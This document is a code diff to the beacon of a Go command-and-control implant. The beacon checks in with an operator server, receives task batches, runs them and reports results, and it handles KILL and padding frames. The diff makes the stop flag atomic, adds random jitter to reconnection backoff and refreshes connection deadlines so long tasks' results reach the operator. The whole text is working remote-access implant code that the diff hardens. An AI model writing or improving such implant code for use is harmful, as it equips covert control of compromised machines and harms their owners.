@@ -10,6 +10,7 @@ import (
 	"net"
 	"net/url"
 	"os"
+	"sync/atomic"
 	"time"
 
 	"github.com/thesyntax1/UmbraC2/implant/go/internal/crypt"
@@ -76,7 +77,9 @@ type Beacon struct {
 	started  time.Time
 	cycles   uint64
 	failures uint64
-	stop     bool
+	// stop is set by Stop and by the exit paths.  It is atomic because
+	// Stop is called from outside the run loop.
+	stop atomic.Bool
 }
 
 // New builds a beacon and fills in the defaults.
@@ -153,7 +156,7 @@ func (b *Beacon) Run(ctx context.Context) error {
 		if err := ctx.Err(); err != nil {
 			return err
 		}
-		if b.stop {
+		if b.stop.Load() {
 			return nil
 		}
 		// The dead man's switch: the operator stopped checking in, so the
@@ -165,13 +168,13 @@ func (b *Beacon) Run(ctx context.Context) error {
 			return nil
 		}
 		keep, err := b.cycle(ctx)
-		if b.stop {
+		if b.stop.Load() {
 			return nil
 		}
 		if err != nil {
 			b.failures++
 			b.logf("cycle failed (%v), backing off", err)
-			if err := b.wait(ctx, b.backoff()); err != nil {
+			if err := b.wait(ctx, jitteredBackoff(b.backoff())); err != nil {
 				return err
 			}
 			continue
@@ -189,7 +192,7 @@ func (b *Beacon) Run(ctx context.Context) error {
 
 // Stop asks the beacon to end after the current cycle.
 func (b *Beacon) Stop() {
-	b.stop = true
+	b.stop.Store(true)
 }
 
 // cycle is one round trip: connect, shake hands, check in, run the
@@ -233,6 +236,7 @@ func (b *Beacon) cycle(ctx context.Context) (bool, error) {
 		return false, fmt.Errorf("write check-in: %w", err)
 	}
 
+	b.refreshDeadline(conn)
 	batch, cancelled, err := b.readBatch(conn, sess)
 	if err != nil {
 		return false, err
@@ -243,6 +247,7 @@ func (b *Beacon) cycle(ctx context.Context) (bool, error) {
 	// carrying.  It is sent after the batch, because a frame between
 	// the check-in and the batch would be sealed with the old keys when
 	// the server has already switched.
+	b.refreshDeadline(conn)
 	if err := b.sendHeartbeat(conn, sess, len(tasks)); err != nil {
 		return false, err
 	}
@@ -270,6 +275,7 @@ func (b *Beacon) cycle(ctx context.Context) (bool, error) {
 			// cancelled state and stores the output, so the operator
 			// sees that nothing ran.
 			b.logf("task %s skipped (cancelled)", id)
+			b.refreshDeadline(conn)
 			b.sendResult(conn, sess, id, &Outcome{Code: 125, Err: "cancelled before execution"})
 			continue
 		}
@@ -278,10 +284,11 @@ func (b *Beacon) cycle(ctx context.Context) (bool, error) {
 			forensicJournalAppend("task", kind)
 		}
 		outcome := b.runTask(kind, args)
+		b.refreshDeadline(conn)
 		if err := b.sendResult(conn, sess, id, &outcome); err != nil {
 			return false, err
 		}
-		if b.stop {
+		if b.stop.Load() {
 			break
 		}
 	}
@@ -291,7 +298,7 @@ func (b *Beacon) cycle(ctx context.Context) (bool, error) {
 	if frame, err := sess.Encrypt(wire.MsgBye, map[string]any{}); err == nil {
 		_ = writeFrame(conn, frame)
 	}
-	return !b.stop, nil
+	return !b.stop.Load(), nil
 }
 
 // readBatch reads the frames between the check-in and the batch.
@@ -333,7 +340,7 @@ func (b *Beacon) readBatch(conn net.Conn, sess *session.Session) (map[string]any
 			return body, cancelled, nil
 		case wire.MsgKill:
 			b.logf("the server sent KILL")
-			b.stop = true
+			b.stop.Store(true)
 			return map[string]any{}, cancelled, nil
 		case wire.MsgPadding:
 			// Padding frames carry random bytes: they only make the
@@ -546,6 +553,33 @@ func (b *Beacon) backoff() time.Duration {
 		d = 5 * time.Minute
 	}
 	return d
+}
+
+// jitteredBackoff spreads a backoff over a window of plus or minus a
+// quarter of its length, so implants that failed together do not all
+// return together when the server comes back.
+func jitteredBackoff(d time.Duration) time.Duration {
+	if d <= 0 {
+		return d
+	}
+	span := d / 4
+	if span <= 0 {
+		return d
+	}
+	return d - span + time.Duration(rand.Int63n(int64(2*span)+1))
+}
+
+// refreshDeadline restarts the connection deadline from now.
+//
+// The deadline a dial sets bounds one piece of I/O, not the whole
+// cycle: a task may run for minutes between the batch and its result,
+// and a deadline counted from the dial would fire in the middle of the
+// result write and lose work that already finished.  A peer that stalls
+// mid-exchange still meets the deadline of the phase it stalls in.
+func (b *Beacon) refreshDeadline(conn net.Conn) {
+	if b.cfg.Timeout > 0 {
+		_ = conn.SetDeadline(time.Now().Add(b.cfg.Timeout))
+	}
 }
 
 // nextInterval draws the interval of the next cycle.
